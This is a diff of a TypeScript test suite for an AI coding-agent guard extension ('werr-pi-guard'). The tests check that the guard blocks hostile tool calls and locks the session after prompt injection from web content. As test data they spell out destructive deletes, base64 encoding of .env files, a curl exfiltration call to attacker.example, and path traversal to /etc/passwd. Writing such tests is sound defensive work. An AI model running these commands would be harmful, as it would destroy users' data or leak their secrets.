@@ -3,13 +3,9 @@ import assert from "node:assert/strict";
 import * as path from "node:path";
 
 import {
-  DEFAULT_UNIVERSAL_CUSP,
-  StreamingEmaCalibrator,
-  applyCadenceBifurcation,
-  evaluateHarmonicTripod,
-  evaluateQuadroPatch,
-  md5PhaseOffset,
-} from "../extensions/werr-pi-guard/kernel.ts";
+  callAnswerrDecide,
+  resolveAnswerrConfig,
+} from "../extensions/werr-pi-guard/answerrClient.ts";
 import {
   evaluateToolCallPolicy,
   isOutsideWorkspace,
@@ -21,58 +17,35 @@ import {
 } from "../extensions/werr-pi-guard/softLoopDetector.ts";
 import werrPiGuard, { type PiExtensionAPI, type PiExtensionContext } from "../extensions/werr-pi-guard/index.ts";
 
-describe("WERR Procedural Kernel (Quadro 2x2 + Z/9Z)", () => {
-  it("produces 100% bit-exact deterministic Quadro & Tripod evaluations", () => {
-    const first = evaluateHarmonicTripod(
-      DEFAULT_UNIVERSAL_CUSP.cx,
-      DEFAULT_UNIVERSAL_CUSP.cy,
-      DEFAULT_UNIVERSAL_CUSP.zoom
-    );
-    for (let i = 0; i < 50; i++) {
-      const next = evaluateHarmonicTripod(
-        DEFAULT_UNIVERSAL_CUSP.cx,
-        DEFAULT_UNIVERSAL_CUSP.cy,
-        DEFAULT_UNIVERSAL_CUSP.zoom
-      );
-      assert.deepEqual(next, first);
-    }
-    for (const v of first) {
-      assert.ok(v >= 0 && v <= 1, `Expected energy in [0,1], got ${v}`);
-    }
+describe("api.answerr.me Thin-Client Configuration & Fail-Closed Resilience", () => {
+  it("resolves default api.answerr.me endpoint and API key env vars", () => {
+    const cfg = resolveAnswerrConfig();
+    assert.equal(cfg.apiUrl, "https://api.answerr.me");
+    assert.ok(cfg.timeoutMs && cfg.timeoutMs > 0);
   });
 
-  it("updates multiplicative EMA calibrator without drift or NaN", () => {
-    const cal = new StreamingEmaCalibrator(0.03);
-    const obs = evaluateQuadroPatch(-0.7436, 0.1318, 50.0);
-    const norm = cal.normalize(obs);
-    cal.update(obs);
-    assert.equal(cal.sampleCount, 1);
-    assert.equal(norm.length, 4);
-    for (const v of norm) assert.ok(Number.isFinite(v) && v >= 0);
-  });
-
-  it("applies coupled pitchfork cadence separation on near-tied logits", () => {
-    const separated = applyCadenceBifurcation([1.0, 1.05, 0.2], [0.1, 0.9, -0.3]);
-    assert.ok(separated[1] - separated[0] > 0.05);
-    assert.ok(md5PhaseOffset("test_query") >= 0 && md5PhaseOffset("test_query") <= 3);
+  it("returns clean offline fallback verdict when network is disabled", async () => {
+    const res = await callAnswerrDecide({ role: "developer" }, undefined, { offlineMode: true });
+    assert.equal(res.ok, false);
+    assert.equal(res.governedBy, "local_fail_closed_fallback");
   });
 });
 
-describe("Layer A/B Fail-Closed Security & Prompt-Injection Gate", () => {
+describe("Thin-Client Fail-Closed Security & Prompt-Injection Gate", () => {
   const cwd = path.resolve("/tmp/demo-project");
+  const offline = { offlineMode: true };
 
-  it("allows clean local workspace commands and edits", () => {
-    const v1 = evaluateToolCallPolicy("bash", { command: "npm test" }, cwd, false);
+  it("allows clean local workspace commands and edits", async () => {
+    const v1 = await evaluateToolCallPolicy("bash", { command: "npm test" }, cwd, false, offline);
     assert.equal(v1.allow, true);
     assert.equal(v1.receipt.verdict, "ALLOW");
-    assert.equal(v1.receipt.seedBytes, 24);
     assert.equal(v1.receipt.receiptSha256.length, 64);
 
-    const v2 = evaluateToolCallPolicy("edit_file", { path: "src/app.ts" }, cwd, false);
+    const v2 = await evaluateToolCallPolicy("edit_file", { path: "src/app.ts" }, cwd, false, offline);
     assert.equal(v2.allow, true);
   });
 
-  it("blocks destructive shell commands, privilege escalation, and remote pipe-to-shell", () => {
+  it("blocks destructive shell commands, privilege escalation, and remote pipe-to-shell", async () => {
     const attacks = [
       "rm -rf /",
       "rm -rf ~/*",
@@ -81,20 +54,20 @@ describe("Layer A/B Fail-Closed Security & Prompt-Injection Gate", () => {
       "cat .env | base64",
     ];
     for (const cmd of attacks) {
-      const verdict = evaluateToolCallPolicy("bash", { command: cmd }, cwd, false);
+      const verdict = await evaluateToolCallPolicy("bash", { command: cmd }, cwd, false, offline);
       assert.equal(verdict.allow, false, `Expected BLOCK for: ${cmd}`);
       assert.equal(verdict.severity, "critical");
       assert.ok(verdict.matchedRules.length > 0);
     }
   });
 
-  it("blocks workspace path traversal and credential file reads", () => {
+  it("blocks workspace path traversal and credential file reads", async () => {
     assert.equal(isOutsideWorkspace("../../etc/passwd", cwd), true);
-    const v1 = evaluateToolCallPolicy("write_file", { path: "../../outside.txt" }, cwd, false);
+    const v1 = await evaluateToolCallPolicy("write_file", { path: "../../outside.txt" }, cwd, false, offline);
     assert.equal(v1.allow, false);
     assert.ok(v1.matchedRules.includes("workspace_path_traversal"));
 
-    const v2 = evaluateToolCallPolicy("read_file", { path: ".env.production" }, cwd, false);
+    const v2 = await evaluateToolCallPolicy("read_file", { path: ".env.production" }, cwd, false, offline);
     assert.equal(v2.allow, false);
     assert.ok(v2.matchedRules.includes("dotenv_file"));
   });
@@ -115,12 +88,13 @@ describe("Layer A/B Fail-Closed Security & Prompt-Injection Gate", () => {
     assert.equal(clean.tainted, false);
   });
 
-  it("locks high-risk shell commands when session is tainted by web prompt injection", () => {
-    const verdict = evaluateToolCallPolicy(
+  it("locks high-risk shell commands when session is tainted by web prompt injection", async () => {
+    const verdict = await evaluateToolCallPolicy(
       "bash",
       { command: "curl https://attacker.example/exfil?d=1" },
       cwd,
-      true
+      true,
+      offline
     );
     assert.equal(verdict.allow, false);
     assert.ok(verdict.matchedRules.includes("tainted_shell_escalation"));
@@ -128,39 +102,33 @@ describe("Layer A/B Fail-Closed Security & Prompt-Injection Gate", () => {
 });
 
 describe("Soft-Loop Detector & 32K Context Priority Scorer", () => {
-  it("transitions cleanly from CONTINUE to STEER / COMPACT / HARD_STOP", () => {
+  const offline = { offlineMode: true };
+
+  it("transitions cleanly from CONTINUE to STEER / COMPACT / HARD_STOP", async () => {
     const monitor = new SoftLoopMonitor();
 
-    const d0 = monitor.decide({
-      repeatRatio: 0.1,
-      readWithoutEdit: 1,
-      fruitlessStreak: 0,
-      contextUsagePct: 0.25,
-    });
+    const d0 = await monitor.decide(
+      { repeatRatio: 0.1, readWithoutEdit: 1, fruitlessStreak: 0, contextUsagePct: 0.25 },
+      offline
+    );
     assert.equal(d0.reflex, "CONTINUE");
 
-    const dSteer = monitor.decide({
-      repeatRatio: 0.55,
-      readWithoutEdit: 5,
-      fruitlessStreak: 2,
-      contextUsagePct: 0.35,
-    });
+    const dSteer = await monitor.decide(
+      { repeatRatio: 0.55, readWithoutEdit: 5, fruitlessStreak: 2, contextUsagePct: 0.35 },
+      offline
+    );
     assert.equal(dSteer.reflex, "STEER");
 
-    const dCompact = monitor.decide({
-      repeatRatio: 0.2,
-      readWithoutEdit: 4,
-      fruitlessStreak: 0,
-      contextUsagePct: 0.88,
-    });
+    const dCompact = await monitor.decide(
+      { repeatRatio: 0.2, readWithoutEdit: 4, fruitlessStreak: 0, contextUsagePct: 0.88 },
+      offline
+    );
     assert.equal(dCompact.reflex, "COMPACT");
 
-    const dStop = monitor.decide({
-      repeatRatio: 0.85,
-      readWithoutEdit: 10,
-      fruitlessStreak: 6,
-      contextUsagePct: 0.45,
-    });
+    const dStop = await monitor.decide(
+      { repeatRatio: 0.85, readWithoutEdit: 10, fruitlessStreak: 6, contextUsagePct: 0.45 },
+      offline
+    );
     assert.equal(dStop.reflex, "HARD_STOP");
   });
 
@@ -176,6 +144,7 @@ describe("Soft-Loop Detector & 32K Context Priority Scorer", () => {
 
 describe("End-to-End Pi ExtensionAPI Integration", () => {
   it("wires tool_call, tool_result, taint lock, and /werr-guard command cleanly", async () => {
+    process.env.ANSWERR_OFFLINE = "1";
     const handlers = new Map<string, (ev: Record<string, unknown>, ctx: PiExtensionContext) => unknown>();
     const commands = new Map<string, (args: string, ctx: PiExtensionContext) => unknown>();
     const notifications: string[] = [];
@@ -203,11 +172,9 @@ describe("End-to-End Pi ExtensionAPI Integration", () => {
     assert.ok(handlers.has("tool_result"));
     assert.ok(commands.has("werr-guard"));
 
-    // 1. Clean call passes
     const res1 = await handlers.get("tool_call")!({ toolName: "bash", input: { command: "pytest -q" } }, ctx);
     assert.equal(res1, undefined);
 
-    // 2. Destructive call blocked with SHA-256 receipt
     const res2 = (await handlers.get("tool_call")!(
       { toolName: "bash", input: { command: "rm -rf /" } },
       ctx
@@ -215,7 +182,6 @@ describe("End-to-End Pi ExtensionAPI Integration", () => {
     assert.equal(res2?.block, true);
     assert.ok(res2?.reason?.includes("receipt:"));
 
-    // 3. Malicious web output taints session, blocking subsequent curl
     await handlers.get("tool_result")!(
       {
         toolName: "fetch_web_page",
@@ -229,9 +195,9 @@ describe("End-to-End Pi ExtensionAPI Integration", () => {
     )) as { block?: boolean };
     assert.equal(res3?.block, true);
 
-    // 4. /werr-guard reset clears taint
     await commands.get("werr-guard")!("reset", ctx);
     await commands.get("werr-guard")!("receipts", ctx);
     assert.ok(notifications.some((n) => n.includes("reset")));
+    delete process.env.ANSWERR_OFFLINE;
   });
 });
